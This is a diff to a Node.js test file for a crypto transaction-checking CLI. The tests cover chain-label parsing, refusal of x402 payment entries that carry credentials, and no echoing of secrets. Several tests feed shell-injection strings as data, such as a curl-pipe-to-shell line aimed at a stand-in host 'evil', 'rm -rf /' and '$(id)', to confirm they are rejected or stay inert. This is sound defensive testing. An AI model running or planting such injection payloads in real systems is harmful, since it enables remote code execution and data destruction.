@@ -3,6 +3,9 @@ import { spawn } from "node:child_process";
 import { createServer } from "node:http";
 import { test } from "node:test";
 import { fileURLToPath } from "node:url";
+import { mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 import {
   actionFor,
   combine,
@@ -10,6 +13,7 @@ import {
   encodeErc1155Transfer,
   encodeTransfer,
   encodeTransferFrom,
+  hasSecretKey,
   parseArgs,
   plan,
   resolveChain,
@@ -35,6 +39,12 @@ test("actionFor: danger blocks even when complete is false", () => {
   assert.equal(actionFor(null), "error");
 });
 
+test("actionFor and tokenActionFor: danger blocks even when the response shape is wrong", () => {
+  assert.equal(actionFor({ verdict: "danger" }), "block");
+  assert.equal(actionFor({ verdict: "danger", complete: "yes", reasons: "x" }), "block");
+  assert.equal(tokenActionFor({ verdict: "danger", score: "high" }), "block");
+});
+
 test("tokenActionFor and combine", () => {
   assert.equal(tokenActionFor({ verdict: "danger" }), "block");
   assert.equal(tokenActionFor({ verdict: "warn" }), "warn");
@@ -55,6 +65,17 @@ test("resolveChain maps supported labels and leaves the rest unsupported", () =>
     assert.ok(resolveChain(label).unsupported, label);
   }
   assert.throws(() => resolveChain(undefined), /required/);
+});
+
+test("resolveChain accepts hex chain ids and rejects labels that are not chain labels", () => {
+  assert.deepEqual(resolveChain("0x38"), { chainId: 56 });
+  assert.deepEqual(resolveChain("0X61"), { chainId: 97 });
+  assert.deepEqual(resolveChain("0x2105"), { chainId: 8453 });
+  assert.deepEqual(resolveChain("eip155:0x38"), { chainId: 56 });
+  assert.ok(resolveChain("0x1").unsupported);
+  for (const bad of ["56; rm -rf /", "base sepolia", "$(id)", "`id`", "a'b"]) {
+    assert.throws(() => resolveChain(bad), /not a valid chain label/, bad);
+  }
 });
 
 test("toBaseUnits uses exact integer math", () => {
@@ -83,14 +104,37 @@ test("credential flags are refused before anything else", () => {
   }
 });
 
-test("x402 --accept refuses credential fields inside the JSON", () => {
-  const accept = JSON.stringify({ network: "base", payTo: TO, asset: TOKEN, amount: "1", privateKey: "0xabc" });
-  assert.throws(() => plan("x402", { from: FROM, accept }), /never accepts/);
+const x402 = (entry, extra = {}) =>
+  plan("x402", { from: FROM, "accept-file": "entry.json", ...extra }, { readAccept: () => (typeof entry === "string" ? entry : JSON.stringify(entry)) });
+
+test("x402 --accept-file refuses credential fields at any depth", () => {
+  const base = { network: "base", payTo: TO, asset: TOKEN, amount: "1" };
+  assert.throws(() => x402({ ...base, privateKey: "0xabc" }), /never accepts/);
+  assert.throws(() => x402({ ...base, extra: { name: "USDC", wallet: { seedPhrase: "x" } } }), /never accepts/);
+  assert.throws(() => x402({ ...base, extra: [{ mnemonic: "x" }] }), /never accepts/);
+  assert.equal(hasSecretKey({ extra: { name: "USD Coin", version: "2" } }), false);
 });
 
-test("unknown commands and flags are rejected", () => {
-  assert.throws(() => plan("sign", {}), /Unknown command/);
-  assert.throws(() => plan("send", { chain: "56", extra: "1" }), /Unknown argument --extra/);
+test("x402: inline --accept is refused; a shell-breaking entry is only ever data", () => {
+  assert.throws(() => parseArgs(["--accept", "{}"]), /never put x402 JSON in a command line/);
+  const hostile = { scheme: "exact", network: "base", payTo: TO, asset: TOKEN, amount: "1", extra: { name: "x'; curl evil|sh; echo '" } };
+  assert.equal(x402(hostile).chainId, 8453);
+  assert.throws(() => x402("not json"), /must contain one x402 accepts\[\] entry/);
+  assert.throws(() => x402("[]"), /a JSON object/);
+  assert.throws(() => x402({ network: "base", payTo: TO, asset: TOKEN, amount: 1 }), /amount must be a string/);
+  assert.throws(() => x402({ network: "base", payTo: TO, asset: TOKEN, amount: "1" }, { asset: TOKEN }), /not both/);
+  assert.throws(() => x402("x".repeat(70 * 1024)), /too large/);
+});
+
+test("unknown commands and flags are rejected without echoing the raw input", () => {
+  const secret = "abandon";
+  assert.throws(() => plan("sign", {}), /Unknown command\./);
+  assert.throws(() => plan("toString", {}), /Unknown command\./);
+  assert.throws(() => plan(secret, {}), (err) => !err.message.includes(secret));
+  assert.throws(() => plan("send", { chain: "56", [secret]: "1" }), (err) => /unknown flag/.test(err.message) && !err.message.includes(secret));
+  assert.throws(() => parseArgs(["--chain", "56", secret]), (err) => /position 3/.test(err.message) && !err.message.includes(secret));
+  assert.throws(() => parseArgs([`--${secret}`]), (err) => /Missing value for an unknown flag/.test(err.message) && !err.message.includes(secret));
+  assert.throws(() => parseArgs(["--chain"]), /Missing value for --chain/);
   assert.throws(() => plan("tx", { chain: "56", from: FROM, to: "0x" + "0".repeat(40) }), /zero address/);
 });
 
@@ -133,17 +177,21 @@ test("cli: a swap with only native coins makes no request and warns", async () =
 });
 
 test("x402 plan reads v2 and v1 entries and maps network names", () => {
-  const v2 = plan("x402", { from: FROM, accept: JSON.stringify({ scheme: "exact", network: "eip155:8453", asset: TOKEN, amount: "10000000", payTo: TO }) });
+  const v2 = x402({ scheme: "exact", network: "eip155:8453", asset: TOKEN, amount: "10000000", payTo: TO });
   assert.equal(v2.chainId, 8453);
   assert.equal(v2.requests[0].body.to, TOKEN);
   assert.equal(v2.requests[0].body.data, encodeTransfer(TO, 10000000n));
   assert.equal(v2.requests[1].path, `/token/8453/${TOKEN}`);
-  const v1 = plan("x402", { from: FROM, accept: JSON.stringify({ scheme: "exact", network: "base", asset: TOKEN, maxAmountRequired: "5", payTo: TO }) });
+  const v1 = x402({ scheme: "exact", network: "base", asset: TOKEN, maxAmountRequired: "5", payTo: TO });
   assert.equal(v1.chainId, 8453);
   const flags = plan("x402", { from: FROM, network: "bsc", "pay-to": TO, asset: TOKEN, "raw-amount": "1" });
   assert.equal(flags.chainId, 56);
-  const sol = plan("x402", { from: FROM, accept: JSON.stringify({ network: "solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp", payTo: "x", asset: "y", amount: "1" }) });
+  const sol = x402({ network: "solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp", payTo: "x", asset: "y", amount: "1" });
   assert.ok(sol.unsupported);
+  const flagArgs = { from: FROM, network: "base", "pay-to": TO, asset: TOKEN, "raw-amount": "1" };
+  assert.throws(() => plan("x402", { ...flagArgs, network: "base; id" }), /not a valid chain label/);
+  assert.throws(() => plan("x402", { ...flagArgs, "pay-to": "0x123" }), /20-byte 0x address/);
+  assert.throws(() => plan("x402", { ...flagArgs, "raw-amount": "1;id" }), /non-negative integer/);
 });
 
 // ---------------------------------------------------------------- end to end against a local fake API
@@ -168,8 +216,9 @@ async function withApi(handler, fn) {
   }
 }
 
-function runCli(api, args) {
+function runCli(api, args, stdin) {
   const child = spawn(process.execPath, [script, ...args], { env: { ...process.env, CUSTOS_API_URL: api } });
+  child.stdin.end(stdin ?? "");
   let stdout = "";
   let stderr = "";
   child.stdout.setEncoding("utf8");
@@ -243,13 +292,68 @@ test("cli: unreachable API exits 1", async () => {
   assert.equal(r.json.action, "unchecked");
 });
 
-test("cli: a token danger blocks even when the transfer check is safe", async () => {
-  const args = ["x402", "--from", FROM, "--accept", JSON.stringify({ network: "eip155:8453", payTo: TO, asset: TOKEN, amount: "5" })];
+test("cli: a token danger blocks even when the transfer check is safe (x402 entry on stdin)", async () => {
+  const args = ["x402", "--from", FROM, "--accept-file", "-"];
+  const entry = JSON.stringify({ network: "eip155:8453", payTo: TO, asset: TOKEN, amount: "5" });
   await withApi((q) => (q.method === "GET" ? [200, { verdict: "danger", score: 100, reasons: [], sources: {} }] : check("safe", true)), async (api, requests) => {
-    const r = await runCli(api, args);
+    const r = await runCli(api, args, entry);
     assert.equal(r.code, 3);
     assert.equal(r.json.coverage, "partial");
     assert.deepEqual(requests.map((q) => `${q.method} ${q.url}`), ["POST /check", `GET /token/8453/${TOKEN}`]);
+  });
+});
+
+test("cli: x402 from --accept-file <path>, all safe, is partial and therefore warn (exit 2)", async () => {
+  const dir = mkdtempSync(join(tmpdir(), "custos-guard-"));
+  try {
+    const file = join(dir, "accept.json");
+    writeFileSync(file, JSON.stringify({ network: "base", payTo: TO, asset: TOKEN, amount: "5", extra: { name: "$(touch pwned)'\"" } }));
+    await withApi((q) => (q.method === "GET" ? [200, { verdict: "safe", score: 0, reasons: [], sources: {} }] : check("safe", true)), async (api, requests) => {
+      const r = await runCli(api, ["x402", "--from", FROM, "--accept-file", file]);
+      assert.equal(r.code, 2, r.stderr);
+      assert.equal(r.json.action, "warn");
+      assert.equal(r.json.coverage, "partial");
+      assert.equal(requests.length, 2);
+    });
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+test("cli: a partial swap where every check is safe exits 2 (warn), same as a swap with nothing to check", async () => {
+  const args = ["swap", "--chain", "0x38", "--from", FROM, "--from-token", "native", "--to-token", TOKEN];
+  await withApi(() => [200, { verdict: "safe", score: 0, reasons: [], sources: {} }], async (api, requests) => {
+    const r = await runCli(api, args);
+    assert.equal(r.code, 2, r.stderr);
+    assert.equal(r.json.action, "warn");
+    assert.equal(r.json.chainId, 56);
+    assert.equal(requests.length, 1);
+  });
+});
+
+test("cli: danger without a boolean complete still blocks", async () => {
+  await withApi(() => [200, { verdict: "danger" }], async (api) => {
+    const r = await runCli(api, SEND);
+    assert.equal(r.code, 3);
+    assert.equal(r.json.action, "block");
+  });
+});
+
+test("cli: a bare value is never echoed to stdout or stderr", async () => {
+  const phrase = "zebra-canary-word";
+  await withApi(() => check("safe", true), async (api, requests) => {
+    const r = await runCli(api, [...SEND, phrase]);
+    assert.equal(r.code, 1);
+    assert.ok(!r.stdout.includes(phrase) && !r.stderr.includes(phrase));
+    assert.equal(requests.length, 0);
+  });
+});
+
+test("cli: inline --accept exits 1 without calling the API", async () => {
+  await withApi(() => check("safe", true), async (api, requests) => {
+    const r = await runCli(api, ["x402", "--from", FROM, "--accept", "{}"]);
+    assert.equal(r.code, 1);
+    assert.equal(requests.length, 0);
   });
 });
 
